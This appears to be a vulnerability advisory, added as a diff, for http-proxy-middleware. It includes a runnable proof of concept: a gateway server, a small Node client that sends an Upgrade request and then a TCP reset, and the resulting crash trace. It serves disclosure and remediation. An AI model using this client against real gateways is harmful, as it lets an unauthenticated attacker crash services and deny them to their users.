@@ -1,0 +1,59 @@
+http-proxy-middleware: Unauthenticated remote gateway crash via an `Upgrade` request to a path outside `pathFilter` followed by a TCP RST (ws: true)
+
+### Proof of concept
+
+1. run `gateway.js`
+```js
+import http from "http";
+import { createProxyMiddleware } from "http-proxy-middleware";
+
+const neverTrigger = () => console.log("neverTrigger");
+
+const proxy = createProxyMiddleware({
+  target: "http://example.com",
+  pathFilter: "/ws",
+  ws: true,
+  on: { error: neverTrigger }
+});
+const server = http.createServer((req, res) => proxy(
+  req,
+  res,
+  () => res.writeHead(404).end()
+));
+server.on("upgrade", proxy.upgrade);
+server.on("error", neverTrigger);
+server.on("clientError", neverTrigger);
+server.listen(5056, "127.0.0.1");
+```
+2. run `client.js`
+```js
+import net from "net";
+
+const socket = net.connect(5056, "127.0.0.1", () => {
+  socket.write("GET / HTTP/1.1\r\nHost: 127.0.0.1\r\nConnection: Upgrade\r\nUpgrade: websocket\r\n\r\n");
+  setTimeout(() => socket.resetAndDestroy(), 100);
+});
+```
+3. gateway process crash
+```
+node:events:505
+    throw er; // Unhandled 'error' event
+    ^
+
+Error: read ECONNRESET
+    at TCP.onStreamRead (node:internal/stream_base_commons:221:20)
+Emitted 'error' event on Socket instance at:
+    at emitErrorNT (node:internal/streams/destroy:170:8)
+    at emitErrorCloseNT (node:internal/streams/destroy:129:3)
+    at process.processTicksAndRejections (node:internal/process/task_queues:90:21) {
+  errno: -54,
+  code: 'ECONNRESET',
+  syscall: 'read'
+}
+
+Node.js v24.22.3
+```
+
+### Impact
+
+A remote unauthenticated attacker can crash the whole gateway process with a single `Upgrade` request and a TCP RST, even when `on.error` and the server's `error` and `clientError` events are all handled.
